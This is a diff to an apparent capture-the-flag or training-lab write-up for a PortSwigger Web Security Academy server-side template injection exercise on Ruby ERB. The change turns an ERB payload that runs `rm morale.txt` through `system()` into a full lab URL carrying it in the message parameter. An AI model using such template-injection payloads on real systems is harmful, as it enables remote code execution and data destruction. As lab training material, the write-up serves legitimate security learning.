@@ -12,7 +12,7 @@
     3. Since lab description says it's an ERB template, payloads can be found in [HackTricks ERB (Ruby) section](https://book.hacktricks.xyz/pentesting-web/ssti-server-side-template-injection#erb-ruby).
     4. After testing with `<%= 7*7 %> = 49`, RCE can be achieved deleting `morale.txt` file like so.
         ```
-        <%= system("rm morale.txt") %>
+        https://uuid.web-security-academy.net/?message=<%= system("rm morale.txt") %>
         ```
 
 </details>
